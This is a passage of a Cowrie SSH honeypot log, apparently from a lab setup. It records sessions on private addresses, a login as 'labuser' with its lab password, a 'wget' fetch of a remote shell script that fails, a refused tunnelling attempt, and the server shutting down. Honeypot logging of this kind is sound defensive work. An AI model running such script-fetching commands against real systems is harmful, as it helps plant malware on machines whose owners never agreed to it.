+	  File "/home/cowrie/cowrie-env/lib/python3.12/site-packages/cowrie/core/download.py", line 147, in fetch
+	    response = yield getattr(treq, method)(
+	twisted.internet.error.NoRouteError: No route to host: 101: Network is unreachable.
+	
+2026-12-14T12:02:34.130189Z [ssh,74cc06546da7,192.168.239.10] CMD: wget http://1.1.1.1/x.sh
+2026-12-14T12:02:34.133512Z [HoneyPotSSHTransport,17,192.168.239.10] Command found: wget http://1.1.1.1/x.sh
+2026-12-14T12:02:34.136427Z [twisted.web.client._HTTP11ClientFactory#info] Starting factory _HTTP11ClientFactory(<function HTTPConnectionPool._newConnection.<locals>.quiescentCallback at 0x781c9572e020>, <HostnameEndpoint 1.1.1.1:80>)
+2026-12-14T12:02:34.136932Z [twisted.web.client._HTTP11ClientFactory#info] Stopping factory _HTTP11ClientFactory(<function HTTPConnectionPool._newConnection.<locals>.quiescentCallback at 0x781c9572e020>, <HostnameEndpoint 1.1.1.1:80>)
+2026-12-14T12:02:34.438248Z [ssh,74cc06546da7,192.168.239.10] Attempt to download file(s) from URL (http://1.1.1.1/x.sh) failed
+2026-12-14T12:02:34.438413Z [cowrie.commands.wget.Command_wget#critical] Unhandled wget error
+	Traceback (most recent call last):
+	  File "/home/cowrie/cowrie-env/lib/python3.12/site-packages/twisted/internet/defer.py", line 1831, in _inlineCallbacks
+	    result = context.run(
+	  File "/home/cowrie/cowrie-env/lib/python3.12/site-packages/twisted/python/failure.py", line 467, in throwExceptionIntoGenerator
+	    return g.throw(self.value.with_traceback(self.tb))
+	  File "/home/cowrie/cowrie-env/lib/python3.12/site-packages/cowrie/core/download.py", line 147, in fetch
+	    response = yield getattr(treq, method)(
+	twisted.internet.error.NoRouteError: No route to host: 101: Network is unreachable.
+	
+2026-12-14T12:02:46.296217Z [ssh,74cc06546da7,192.168.239.10] CMD: exit
+2026-12-14T12:02:46.298464Z [HoneyPotSSHTransport,17,192.168.239.10] Command found: exit 
+2026-12-14T12:02:46.298813Z [HoneyPotSSHTransport,17,192.168.239.10] exitCode: 1
+2026-12-14T12:02:46.299645Z [ssh,74cc06546da7,192.168.239.10] Closing TTY Log: var/lib/cowrie/tty/3c44e3ecf8c338a5cff9f768d0cc9b8b518180f881d42c740ac7cf0475b2c543 after 39448 milliseconds
+2026-12-14T12:02:46.299744Z [HoneyPotSSHTransport,17,192.168.239.10] sending close 0
+2026-12-14T12:02:46.302651Z [HoneyPotSSHTransport,17,192.168.239.10] remote close
+2026-12-14T12:02:46.303061Z [HoneyPotSSHTransport,17,192.168.239.10] Got remote error, code 11 reason: b'disconnected by user'
+2026-12-14T12:02:46.304157Z [HoneyPotSSHTransport,17,192.168.239.10] avatar labuser logging out
+2026-12-14T12:02:46.304280Z [HoneyPotSSHTransport,17,192.168.239.10] connection lost
+2026-12-14T12:02:46.304712Z [ssh,74cc06546da7,192.168.239.10] Connection lost after 42578 milliseconds
+2026-12-14T12:02:46.328663Z [ssh,ae0125856f08,192.168.239.10] New connection: 192.168.239.10:44404 (192.168.239.20:2222) [session: ae0125856f08]
+2026-12-14T12:02:46.330766Z [ssh,ae0125856f08,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T12:02:46.332550Z [ssh,ae0125856f08,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T12:02:49.359362Z [ssh,ae0125856f08,192.168.239.10] login attempt [labuser/LabOnly-2026] succeeded
+2026-12-14T12:02:49.359574Z [HoneyPotSSHTransport,18,192.168.239.10] Initialized emulated server as architecture: linux-x64-lsb
+2026-12-14T12:02:52.402994Z [HoneyPotSSHTransport,18,192.168.239.10] channel open failed
+	Traceback (most recent call last):
+	  File "/home/cowrie/cowrie-env/lib/python3.12/site-packages/twisted/conch/ssh/connection.py", line 147, in ssh_CHANNEL_OPEN
+	    channel = self.getChannel(channelType, windowSize, maxPacket, packet)
+	  File "/home/cowrie/cowrie-env/lib/python3.12/site-packages/twisted/conch/ssh/connection.py", line 584, in getChannel
+	    chan = self.transport.avatar.lookupChannel(
+	  File "/home/cowrie/cowrie-env/lib/python3.12/site-packages/cowrie/shell/avatar.py", line 69, in lookupChannel
+	    raise ConchError(
+	twisted.conch.error.ConchError: (3, "unknown channel: b'direct-tcpip'")
+	
+2026-12-14T12:02:53.412848Z [HoneyPotSSHTransport,18,192.168.239.10] Got remote error, code 11 reason: b'disconnected by user'
+2026-12-14T12:02:53.413489Z [HoneyPotSSHTransport,18,192.168.239.10] avatar labuser logging out
+2026-12-14T12:02:53.413589Z [HoneyPotSSHTransport,18,192.168.239.10] connection lost
+2026-12-14T12:02:53.414275Z [ssh,ae0125856f08,192.168.239.10] Connection lost after 7085 milliseconds
+2026-12-14T12:27:38.234205Z [twisted.internet.base#info] Received SIGTERM, shutting down.
+2026-12-14T12:27:38.236449Z [-] (TCP Port 2223 Closed)
+2026-12-14T12:27:38.237183Z [cowrie.telnet.factory.HoneyPotTelnetFactory#info] Stopping factory <cowrie.telnet.factory.HoneyPotTelnetFactory object at 0x781c9814ade0>
+2026-12-14T12:27:38.237391Z [-] (TCP Port 2222 Closed)
+2026-12-14T12:27:38.237828Z [cowrie.ssh.factory.CowrieSSHFactory#info] Stopping factory <cowrie.ssh.factory.CowrieSSHFactory object at 0x781c976f9d30>
+2026-12-14T12:27:38.239855Z [twisted.internet.base#info] Main loop terminated.
+2026-12-14T12:27:38.242448Z [twisted.scripts._twistd_unix.UnixAppLogger#info] Server Shut Down.
